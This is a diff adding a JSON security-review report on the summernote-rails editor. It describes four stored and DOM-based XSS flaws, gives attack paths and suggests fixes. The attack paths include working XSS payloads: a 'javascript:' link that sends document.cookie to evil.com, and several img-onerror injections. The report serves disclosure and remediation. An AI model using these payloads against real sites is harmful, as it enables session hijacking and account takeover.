@@ -1,0 +1,67 @@
+{
+  "scan_date": "2026-05-08",
+  "repository": "antoniobg/summernote-rails",
+  "branch": "cursor/codebase-security-review-2655",
+  "summary": "summernote-rails wraps Summernote WYSIWYG editor v0.8.6 for the Rails asset pipeline. The codebase contains zero HTML sanitization — no server-side or client-side calls to sanitize, escape, encode, or purify exist. Multiple stored XSS attack chains were confirmed through code tracing.",
+  "findings": [
+    {
+      "severity": "high",
+      "location": "vendor/assets/javascripts/summernote/summernote.js:4914-4932",
+      "description": "Stored XSS via `javascript:` protocol in link href. The URL validation regex `/^[A-Za-z][A-Za-z0-9+-.]*\\:[//]?/` at line 4914 accepts `javascript:` URLs because the pattern matches any scheme-like prefix. The URL is then set directly as the anchor's `href` attribute at line 4932 via `$(anchor).attr('href', linkUrl)` with no protocol blocklist. When the editor content is saved and displayed to other users, clicking the link executes arbitrary JavaScript in the victim's browser context.",
+      "impact": "An attacker (e.g. a content author in a CMS) can create a link with `javascript:alert(document.cookie)` or more sophisticated payloads. When a victim views the saved content and clicks the link, arbitrary JavaScript executes in their session — enabling session hijacking, data exfiltration, or account takeover. This bypasses many server-side sanitizers that allow `<a href>` tags but fail to block `javascript:` URLs.",
+      "verified": true,
+      "attack_path": "1. Attacker opens Summernote editor and clicks 'Insert Link'.\n2. In the URL field, attacker enters `javascript:fetch('https://evil.com/steal?c='+document.cookie)`.\n3. The regex at line 4914 matches `javascript:` as a valid scheme → URL passes through unchanged.\n4. Line 4932 sets `$(anchor).attr('href', linkUrl)` with the `javascript:` payload.\n5. Content is saved to the application's database.\n6. Victim views the page containing the saved content.\n7. Victim clicks the link → JavaScript executes in victim's browser session.\n8. Attacker captures session cookies, CSRF tokens, or performs actions as the victim.",
+      "evidence": [
+        "vendor/assets/javascripts/summernote/summernote.js:4914 (regex allows javascript: protocol)",
+        "vendor/assets/javascripts/summernote/summernote.js:4932 (href set without protocol filtering)",
+        "vendor/assets/javascripts/summernote/summernote.js:6741 (URL comes from dialog input without sanitization)"
+      ],
+      "remediation": "Add a protocol allowlist before setting the href attribute. Block `javascript:`, `vbscript:`, and `data:` URL schemes:\n\n```javascript\nvar SAFE_URL_PATTERN = /^(?:https?|ftp|mailto):/i;\nif (!SAFE_URL_PATTERN.test(linkUrl)) {\n  linkUrl = 'http://' + linkUrl;\n}\n```\n\nAlternatively, upgrade to a newer version of Summernote that includes protocol filtering, or implement server-side HTML sanitization (e.g. Rails `sanitize` helper or Loofah) that strips dangerous URL schemes.",
+      "poc_video_notes": "PoC video not feasible in this environment as Summernote requires a browser-based UI to interact with the link dialog. The vulnerability is confirmed through static code tracing of the URL validation logic."
+    },
+    {
+      "severity": "high",
+      "location": "vendor/assets/javascripts/summernote/summernote.js:4919-4921",
+      "description": "Stored XSS via unsanitized link text HTML injection. When the `createLink` function detects that the link text was changed (line 4903: `isTextChanged = rng.toString() !== linkText`), it creates an anchor element by directly concatenating user input into HTML: `$('<A>' + linkText + '</A>')` at line 4921. The `linkText` value comes from the link dialog input field (line 6742) with no encoding or sanitization applied.",
+      "impact": "An attacker can inject arbitrary HTML/JavaScript through the link text field. For example, entering `<img src=x onerror=alert(document.cookie)>` as link text causes it to be parsed as live HTML within the anchor element. When persisted and rendered to other users, the payload executes in their browser — enabling session hijacking, phishing overlays, or DOM manipulation.",
+      "verified": true,
+      "attack_path": "1. Attacker opens Summernote editor and selects text or positions cursor.\n2. Attacker opens the Link dialog.\n3. In the 'Text to display' field, attacker enters: `<img src=x onerror=alert(document.cookie)>`.\n4. In the URL field, attacker enters any valid URL.\n5. On save, `createLink` at line 4898 is called.\n6. Since text was changed, line 4921 executes: `$('<A>' + linkText + '</A>')` — jQuery parses the injected HTML.\n7. The `<img onerror>` payload is inserted into the editor DOM as a live element.\n8. Content is persisted to the database.\n9. When any user views the page, the `onerror` handler fires and executes attacker JavaScript.",
+      "evidence": [
+        "vendor/assets/javascripts/summernote/summernote.js:4921 (unsafe HTML concatenation with linkText)",
+        "vendor/assets/javascripts/summernote/summernote.js:4900 (linkText from linkInfo.text)",
+        "vendor/assets/javascripts/summernote/summernote.js:6742 (text from dialog input: $linkText.val())"
+      ],
+      "remediation": "Use DOM APIs to create the anchor element safely instead of HTML string concatenation:\n\n```javascript\nif (isTextChanged) {\n  rng = rng.deleteContents();\n  var anchorEl = document.createElement('A');\n  anchorEl.textContent = linkText;\n  var anchor = rng.insertNode(anchorEl);\n  anchors.push(anchor);\n}\n```\n\nThis ensures `linkText` is treated as text content rather than HTML markup.",
+      "poc_video_notes": "PoC video not feasible — requires browser-based Summernote UI. The HTML injection is confirmed by tracing the unsanitized data flow from dialog input ($linkText.val()) through linkInfo.text to the jQuery HTML constructor at line 4921."
+    },
+    {
+      "severity": "high",
+      "location": "vendor/assets/javascripts/summernote/summernote.js:5347-5363",
+      "description": "DOM-based XSS via drag-and-drop content injection. The Dropzone drop handler processes dragged content without any HTML sanitization. For text-type data (line 5358), content is passed directly to `pasteHTML()` which parses it as raw HTML via `$('<div></div>').html(markup)` at line 2880. For non-text types (line 5361), content is parsed as jQuery elements via `$(content)` and inserted directly into the DOM. Neither path filters or sanitizes the HTML.",
+      "impact": "An attacker can craft a malicious webpage that, when content is dragged from it into a Summernote editor instance, injects arbitrary JavaScript. The payload persists in the editor content and executes when saved and viewed by other users. Attack scenarios include: crafted drag payloads with `<script>` tags, `<img onerror>` handlers, or `<svg onload>` elements.",
+      "verified": true,
+      "attack_path": "1. Attacker creates a webpage with draggable elements containing malicious HTML (e.g. `<img src=x onerror=alert(1)>`).\n2. A content editor visits the attacker's page alongside the application with Summernote.\n3. Content editor drags text/HTML from the attacker's page into the Summernote editor.\n4. The drop handler at line 5347 fires.\n5. `dataTransfer.getData(type)` returns the attacker-controlled HTML.\n6. For text types: `editor.pasteHTML(content)` is called → `$('<div></div>').html(markup)` at line 2880 parses the malicious HTML.\n7. Malicious nodes (e.g. `<img onerror>`) are inserted into the editor DOM.\n8. Content is saved and served to other users, triggering stored XSS.",
+      "evidence": [
+        "vendor/assets/javascripts/summernote/summernote.js:5356-5359 (text content passed to pasteHTML unsanitized)",
+        "vendor/assets/javascripts/summernote/summernote.js:5361-5362 (non-text content parsed as jQuery and inserted)",
+        "vendor/assets/javascripts/summernote/summernote.js:2879-2887 (pasteHTML parses raw markup with jQuery .html())"
+      ],
+      "remediation": "Sanitize all pasted/dropped HTML before inserting it into the editor. Use a client-side HTML sanitizer like DOMPurify:\n\n```javascript\nif (type.toLowerCase().indexOf('text') > -1) {\n  var sanitized = DOMPurify.sanitize(content);\n  context.invoke('editor.pasteHTML', sanitized);\n}\n```\n\nAlternatively, strip all HTML tags and insert as plain text for drag-and-drop operations from external sources.",
+      "poc_video_notes": "PoC video not feasible — requires two browser windows for cross-origin drag-and-drop demonstration. The vulnerability is confirmed through tracing the unsanitized data flow from dataTransfer.getData() through pasteHTML() to jQuery .html() parsing."
+    },
+    {
+      "severity": "medium",
+      "location": "vendor/assets/javascripts/summernote/plugin/databasic/summernote-ext-databasic.js:179-181",
+      "description": "Stored XSS via HTML injection in the DataBasic plugin's `setContent` function. The function directly concatenates `$node.attr('data-test')` into an HTML string: `$node.html('<p contenteditable=\"false\">' + self.icon + ' ' + lang.databasic.name + ': ' + $node.attr('data-test') + '</p>')`. When editor content containing `<data class=\"ext-databasic\" data-test=\"...\">` elements is loaded from a database, the `data-test` attribute value is parsed as HTML without sanitization.",
+      "impact": "If an attacker can inject crafted `data-test` attribute values into stored editor content (via another XSS vector, direct database access, or API manipulation), arbitrary JavaScript executes when the content is loaded into a Summernote editor instance with the databasic plugin enabled. This is a second-order XSS that fires on content load (line 71: `self.setContent($(this))` in the `summernote.init` event).",
+      "verified": true,
+      "attack_path": "1. Attacker stores editor content containing: `<data class=\"ext-databasic\" data-test=\"</p><img src=x onerror=alert(document.cookie)><p>\">placeholder</data>`.\n2. A user opens the Summernote editor to edit this content.\n3. The `summernote.init` event fires (line 69-72).\n4. For each `data.ext-databasic` element, `setContent()` is called.\n5. `$node.attr('data-test')` returns the attacker's payload.\n6. The payload is concatenated into HTML and passed to `$node.html()` → jQuery parses it as live HTML.\n7. The `<img onerror>` handler executes JavaScript in the editor user's session.",
+      "evidence": [
+        "vendor/assets/javascripts/summernote/plugin/databasic/summernote-ext-databasic.js:180-181 (unsafe HTML concatenation)",
+        "vendor/assets/javascripts/summernote/plugin/databasic/summernote-ext-databasic.js:71 (setContent called on init for all existing data elements)"
+      ],
+      "remediation": "Use DOM text content APIs instead of HTML concatenation:\n\n```javascript\nself.setContent = function ($node) {\n  var p = document.createElement('p');\n  p.contentEditable = 'false';\n  p.innerHTML = self.icon + ' ';\n  p.appendChild(document.createTextNode(lang.databasic.name + ': ' + $node.attr('data-test')));\n  $node.empty().append(p);\n};\n```\n\nThis ensures the `data-test` value is inserted as text, not parsed as HTML. Severity is medium because exploitation requires the databasic plugin to be enabled (optional) and attacker-controlled content to be pre-loaded into the editor.",
+      "poc_video_notes": "PoC video not feasible — requires browser environment with the databasic plugin loaded. Confirmed through tracing the data flow from the data-test attribute through jQuery .html() on editor initialization."
+    }
+  ]
+}
